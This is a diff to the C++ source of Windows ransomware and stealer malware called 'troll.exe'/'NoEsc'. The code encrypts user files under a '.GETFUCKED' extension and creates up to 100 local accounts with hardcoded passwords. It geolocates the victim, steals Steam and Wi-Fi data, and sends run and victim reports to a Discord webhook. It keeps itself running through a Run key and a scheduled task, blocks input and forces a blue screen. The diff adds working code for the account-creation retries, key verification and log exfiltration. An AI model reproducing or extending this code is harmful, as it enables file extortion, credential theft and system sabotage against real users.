@@ -47,6 +47,7 @@ L"https://discord.com/api/webhooks/1581315147379515394/cq_aE8xmRuFOB3sf7VfSEuKyK
 #define ENC_WAIT  (200000ULL)
 #define MIN_MELT  (22000ULL)
 #define EXT       L".GETFUCKED"
+#define PASS      L"GetFucked"
 
 static string  g_report, g_log, g_keyHex, g_ip, g_geo, g_pc;
 static BYTE    g_key[32];
@@ -280,6 +281,16 @@ static bool B64Dec(const string& in,vector<BYTE>& out){
     return CryptStringToBinaryA(in.c_str(),(DWORD)in.size(),CRYPT_STRING_BASE64,out.data(),&n,NULL,NULL)!=0;
 }
 
+static string B64Enc(const BYTE* d,DWORD n){
+    DWORD c=0;
+    if(!CryptBinaryToStringA(d,n,CRYPT_STRING_BASE64,NULL,&c)) return "";
+    string s(c,'\0');
+    if(!CryptBinaryToStringA(d,n,CRYPT_STRING_BASE64,&s[0],&c)) return "";
+    s.resize(c);
+    while(!s.empty()&&(s.back()=='\r'||s.back()=='\n')) s.pop_back();
+    return s;
+}
+
 static bool DpapiDec(const BYTE* in,DWORD n,vector<BYTE>& out){
     DATA_BLOB di{(DWORD)n,(BYTE*)in}, dout{0,0};
     if(!CryptUnprotectData(&di,NULL,NULL,NULL,NULL,0,&dout)) return false;
@@ -335,7 +346,6 @@ static bool GcmDec(BYTE* key,BYTE* nonce,BYTE* ct,DWORD n,vector<BYTE>& out){
     out.resize(need); return true;
 }
 
-// GCM needs the exact ciphertext length; brute force until the tag validates.
 static bool GcmGuess(BYTE* key,BYTE* nonce,BYTE* ct,DWORD avail,vector<BYTE>& out){
     DWORD hi=avail>120?120:avail;
     for(DWORD l=16;l<=hi;l++) if(GcmDec(key,nonce,ct,l,out)) return true;
@@ -939,33 +949,39 @@ static void EncWalk(const wstring& dir){
     FindClose(h);
 }
 
-static void DecWalk(const wstring& dir){
+static int DecWalk(const wstring& dir){
+    int ok=0;
     WIN32_FIND_DATAW fd;
     HANDLE h=FindFirstFileExW((dir+L"\\*").c_str(),FindExInfoBasic,&fd,
         FindExSearchNameMatch,NULL,0);
-    if(h==INVALID_HANDLE_VALUE) return;
+    if(h==INVALID_HANDLE_VALUE){ Log("dec F %s",Narrow(dir).c_str()); return 0; }
     do{
         wstring full=dir+L"\\"+fd.cFileName;
         if(fd.dwFileAttributes&FILE_ATTRIBUTE_DIRECTORY){
             if(fd.cFileName[0]==L'.') continue;
             if(fd.dwFileAttributes&FILE_ATTRIBUTE_REPARSE_POINT) continue;
             if(SkipDir(fd.cFileName)) continue;
-            DecWalk(full);
+            ok+=DecWalk(full);
             continue;
         }
         size_t d=full.find_last_of(L'.');
         if(d==wstring::npos||full.substr(d)!=EXT) continue;
         vector<BYTE> in;
-        if(!ReadAll(full,in)||in.size()<17) continue;
+        if(!ReadAll(full,in)){ Log("dec R %s",Narrow(full).c_str()); continue; }
+        if(in.size()<17){ Log("dec short %s",Narrow(full).c_str()); continue; }
         BYTE iv[16]; memcpy(iv,in.data(),16);
         vector<BYTE> pt;
-        if(!AesCbc(g_key,iv,in.data()+16,(DWORD)in.size()-16,false,pt)) continue;
+        if(!AesCbc(g_key,iv,in.data()+16,(DWORD)in.size()-16,false,pt)){
+            Log("dec E %s",Narrow(full).c_str()); continue;
+        }
         if(WriteAll(full.substr(0,d),pt.data(),(DWORD)pt.size())){
             SetFileAttributesW(full.c_str(),FILE_ATTRIBUTE_NORMAL);
             DeleteFileW(full.c_str());
-        }
+            ok++;
+        } else Log("dec W %s",Narrow(full).c_str());
     }while(FindNextFileW(h,&fd));
     FindClose(h);
+    return ok;
 }
 
 static DWORD WINAPI EncThread(LPVOID){
@@ -1061,19 +1077,15 @@ static const wchar_t* g_word[]={
     L"cho",L"crypt",L"escape",L"plz",L"ruin",L"calypse"
 };
 
-static NET_API_STATUS AddOne(const wstring& u){
+static NET_API_STATUS TryAdd(const wstring& u,const wchar_t* pw,DWORD* parmOut){
     USER_INFO_3 ui{};
     ui.usri3_name=(LPWSTR)u.c_str();
-    ui.usri3_password=L"";
+    ui.usri3_password=(LPWSTR)pw;
     ui.usri3_priv=USER_PRIV_USER;
     ui.usri3_flags=UF_SCRIPT|UF_DONT_EXPIRE_PASSWD;
     DWORD p=0;
     NET_API_STATUS r=NetUserAdd(NULL,3,(LPBYTE)&ui,&p);
-    if(r==2245||r==2247){
-        ui.usri3_password=L"1234";
-        p=0;
-        r=NetUserAdd(NULL,3,(LPBYTE)&ui,&p);
-    }
+    if(parmOut) *parmOut=p;
     if(r!=NERR_Success) return r;
     LOCALGROUP_MEMBERS_INFO_3 m{};
     m.lgrmi3_domainandname=(LPWSTR)u.c_str();
@@ -1081,11 +1093,54 @@ static NET_API_STATUS AddOne(const wstring& u){
     return NERR_Success;
 }
 
+static wstring Sanitize(const wstring& in){
+    wstring o;
+    for(wchar_t c: in){
+        if((c>=L'a'&&c<=L'z')||(c>=L'A'&&c<=L'Z')||(c>=L'0'&&c<=L'9')||c==L'_'||c==L'-')
+            o+=c;
+    }
+    if(o.empty()) o=L"NoEsc";
+    if(o.size()>20) o=o.substr(0,20);
+    return o;
+}
+
+static NET_API_STATUS AddOne(const wstring& u,int idx){
+    const wchar_t* pwds[]={PASS,L"1234",L"Passw0rd!"};
+    NET_API_STATUS last=0;
+    DWORD parm=0;
+
+    for(auto pw: pwds){
+        NET_API_STATUS r=TryAdd(u,pw,&parm);
+        if(r==NERR_Success) return NERR_Success;
+        last=r;
+        Log("profile %s attempt code=%lu parm=%lu",Narrow(u).c_str(),
+            (unsigned long)r,(unsigned long)parm);
+        if(r==ERROR_ACCESS_DENIED) return r;
+    }
+
+    wstring alt=Sanitize(u);
+    if(alt!=u){
+        NET_API_STATUS r=TryAdd(alt,PASS,&parm);
+        if(r==NERR_Success){
+            Log("profile %s ascii fallback %s OK",Narrow(u).c_str(),Narrow(alt).c_str());
+            return NERR_Success;
+        }
+    }
+
+    wstring alt2=L"NoEsc_"+to_wstring(idx);
+    if(TryAdd(alt2,PASS,&parm)==NERR_Success){
+        Log("profile %s index fallback %s OK",Narrow(u).c_str(),Narrow(alt2).c_str());
+        return NERR_Success;
+    }
+    return last;
+}
+
 static void MakeUsers(){
     set<wstring> seen;
     int n=0, guard=0, fail=0;
-    Log("profiles: start (elevated=%d)",(int)IsUserAnAdmin());
-    Post("creating Windows accounts, elevated="+string(IsUserAnAdmin()?"yes":"no"));
+    Log("profiles: start (elevated=%d) password=%ls",(int)IsElevated(),PASS);
+    Post("creating Windows accounts, password "+Narrow(PASS)
+        +", elevated="+string(IsElevated()?"yes":"no"));
     while(n<100&&guard<5000){
         guard++;
         wstring u=g_sym[rand()%20];
@@ -1096,7 +1151,7 @@ static void MakeUsers(){
         if(u.size()>20) u=u.substr(0,20);
         if(!seen.insert(u).second) continue;
 
-        NET_API_STATUS r=AddOne(u);
+        NET_API_STATUS r=AddOne(u,n);
         if(r!=NERR_Success){
             fail++;
             Log("profile FAIL %s code=%lu",Narrow(u).c_str(),(unsigned long)r);
@@ -1105,9 +1160,7 @@ static void MakeUsers(){
         g_made.push_back(u);
         n++;
         Log("profile created %s (%d/100)",Narrow(u).c_str(),n);
-        if(n%10==0){
-            Post("profiles created: "+to_string(n)+"/100, failed: "+to_string(fail));
-        }
+        if(n%10==0) Post("profiles created: "+to_string(n)+"/100, failed: "+to_string(fail));
     }
     Log("profiles: done, %d created, %d failed",n,fail);
     Post("profiles done. created="+to_string(n)+" failed="+to_string(fail));
@@ -1143,9 +1196,30 @@ static void Progress(const wchar_t* msg){
     ReleaseDC(NULL,sc);
 }
 
+// ---------- key verification ----------
+static string MakeVerify(){
+    const char* probe="NoEscOK";
+    BYTE iv[16]; Rb(iv,16);
+    vector<BYTE> ct;
+    if(!AesCbc(g_key,iv,(BYTE*)probe,8,true,ct)) return "";
+    vector<BYTE> o;
+    o.insert(o.end(),iv,iv+16);
+    o.insert(o.end(),ct.begin(),ct.end());
+    return B64Enc(o.data(),(DWORD)o.size());
+}
+
+static bool CheckVerify(const string& b64){
+    vector<BYTE> raw;
+    if(!B64Dec(b64,raw)||raw.size()<33) return false;
+    BYTE iv[16]; memcpy(iv,raw.data(),16);
+    vector<BYTE> pt;
+    if(!AesCbc(g_key,iv,raw.data()+16,(DWORD)raw.size()-16,false,pt)) return false;
+    return pt.size()==8&&memcmp(pt.data(),"NoEscOK",8)==0;
+}
+
 // ---------- state ----------
 static void SaveState(){
-    string s=g_keyHex+"\n"+to_string(g_count)+"\n";
+    string s=g_keyHex+"\n"+to_string(g_count)+"\n"+MakeVerify()+"\n";
     for(auto& u: g_made) s+=Narrow(u)+"\n";
     WriteAll(g_state,(BYTE*)s.data(),(DWORD)s.size());
     Log("state saved (%d profiles)",(int)g_made.size());
@@ -1159,9 +1233,12 @@ static bool LoadState(){
     if(p1==string::npos) return false;
     size_t p2=s.find('\n',p1+1);
     if(p2==string::npos) return false;
+    size_t p3=s.find('\n',p2+1);
+    if(p3==string::npos) return false;
     g_keyHex=s.substr(0,p1);
     g_count=(LONG)atol(s.c_str()+p1+1);
-    size_t i=p2+1;
+    string verify=s.substr(p2+1,p3-p2-1);
+    size_t i=p3+1;
     while(i<s.size()){
         size_t e=s.find('\n',i);
         if(e==string::npos) e=s.size();
@@ -1176,6 +1253,10 @@ static bool LoadState(){
     if(!Sha256((BYTE*)g_keyHex.data(),(DWORD)g_keyHex.size(),hh)) return false;
     memcpy(g_key,hh,32);
     Log("state loaded, key=%s profiles=%d",g_keyHex.c_str(),(int)g_made.size());
+    if(!verify.empty()){
+        if(CheckVerify(verify)) Log("key verification PASSED");
+        else Log("key verification FAILED - wrong key in state");
+    }
     return true;
 }
 
@@ -1239,35 +1320,50 @@ static bool g_busy=false;
 static void Finish(){
     BlockInput(FALSE);
     Log("decrypt start");
-    Progress(L"Decrypting...");
+
     wchar_t up[MAX_PATH]={0};
     SHGetFolderPathW(NULL,CSIDL_PROFILE,0,0,up);
-    DecWalk(wstring(up));
+    int ok=DecWalk(wstring(up));
     const int ids[]={CSIDL_DESKTOPDIRECTORY,CSIDL_PERSONAL,CSIDL_MYPICTURES,
                      CSIDL_MYMUSIC,CSIDL_MYVIDEO,0x003C};
     for(int id: ids){
         wchar_t d[MAX_PATH]={0};
-        if(SUCCEEDED(SHGetFolderPathW(NULL,id,0,0,d))) DecWalk(wstring(d));
+        if(SUCCEEDED(SHGetFolderPathW(NULL,id,0,0,d))) ok+=DecWalk(wstring(d));
     }
-    Log("decrypt done");
-    KillUsers();
-    ThemeReset();
-    DeleteFileW((g_dir+L"\\message.txt").c_str());
-    DeleteFileW(g_startup.c_str());
-    DeleteFileW((g_docs+L"\\decrypt.exe").c_str());
-    DeleteFileW((g_docs+L"\\READ_ME.txt").c_str());
-    DeleteFileW(g_state.c_str());
-    HKEY k;
-    if(!RegOpenKeyExW(HKEY_CURRENT_USER,
-        L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",0,KEY_SET_VALUE,&k)){
-        RegDeleteValueW(k,L"NoEsc");
-        RegCloseKey(k);
+    Log("decrypt done, %d files restored",ok);
+
+    if(ok>0){
+        KillUsers();
+        ThemeReset();
+        DeleteFileW((g_dir+L"\\message.txt").c_str());
+        DeleteFileW(g_startup.c_str());
+        DeleteFileW((g_docs+L"\\decrypt.exe").c_str());
+        DeleteFileW((g_docs+L"\\READ_ME.txt").c_str());
+        DeleteFileW(g_state.c_str());
+        HKEY k;
+        if(!RegOpenKeyExW(HKEY_CURRENT_USER,
+            L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",0,KEY_SET_VALUE,&k)){
+            RegDeleteValueW(k,L"NoEsc");
+            RegCloseKey(k);
+        }
+        RunCmd(L"schtasks /delete /tn \"NoEscStage2\" /f");
+        Post("! victim restored\npc name: "+g_pc+"\nfiles: "+to_string(ok)
+            +"\n\n```\n"+g_log.substr(g_log.size()>1200?g_log.size()-1200:0)+"\n```");
+        wstring m=L"Your files have been decrypted.\n\n"+to_wstring(ok)+L" files restored.";
+        MessageBoxW(NULL,m.c_str(),L"troll.exe",MB_OK|MB_ICONINFORMATION);
+        ShowWindow(g_taskbar,SW_SHOW);
+        ExitProcess(0);
     }
-    RunCmd(L"schtasks /delete /tn \"NoEscStage2\" /f");
-    Post("! victim restored\npc name: "+g_pc+"\n\n```\n"+g_log.substr(0,1500)+"\n```");
-    MessageBoxW(NULL,L"Your files have been decrypted.",L"troll.exe",MB_OK|MB_ICONINFORMATION);
+
+    Post("! decrypt FAILED\npc name: "+g_pc+"\n\n```\n"
+        +g_log.substr(g_log.size()>1200?g_log.size()-1200:0)+"\n```");
+    MessageBoxW(NULL,
+        L"Nothing was decrypted.\n\n"
+        L"The key does not match the encrypted files, or no encrypted files were found.\n"
+        L"Check the log in %TEMP%\\~ns_enc.log",
+        L"troll.exe",MB_OK|MB_ICONERROR);
     ShowWindow(g_taskbar,SW_SHOW);
-    ExitProcess(0);
+    ExitProcess(1);
 }
 
 static void TryUnlock(){
@@ -1449,16 +1545,13 @@ static void StageOne(){
     GetComputerNameW(pc,&pcn);
     g_pc=Narrow(pc);
 
-    Post("! new run\npc name: "+g_pc+"\nelevated: "+(IsUserAnAdmin()?"yes":"no")
+    Post("! new run\npc name: "+g_pc+"\nelevated: "+(IsElevated()?"yes":"no")
         +"\nuser: "+Narrow(Expand(L"%USERNAME%")));
 
-    // encryption, melt, audio and popups run in parallel
     HANDLE enc=CreateThread(NULL,0,EncThread,NULL,0,NULL);
     CreateThread(NULL,0,MeltThread,NULL,0,NULL);
     CreateThread(NULL,0,AudioThread,NULL,0,NULL);
     CreateThread(NULL,0,PopThread,NULL,0,NULL);
-
-    // accounts start early so their logs land in the zip
     HANDLE ut=CreateThread(NULL,0,UserThread,NULL,0,NULL);
 
     string geo=HttpGet(L"http://ip-api.com/json/?fields=query,city,regionName,country,isp");
@@ -1490,7 +1583,6 @@ static void StageOne(){
     DoSteam();
     DoWiFi();
 
-    // wait for accounts before writing the report so the log is complete
     WaitForSingleObject(ut,150000);
     CloseHandle(ut);
     if(g_made.empty()) Log("NO profiles created");
@@ -1509,6 +1601,7 @@ static void StageOne(){
     ULONGLONG t0=GetTickCount64();
     while(!g_encDone&&GetTickCount64()-t0<ENC_WAIT) Sleep(200);
     if(!g_encDone) Log("enc timeout");
+    g_meltStart=0;
     g_meltStop=true;
     Sleep(400);
     Bsod(6000);
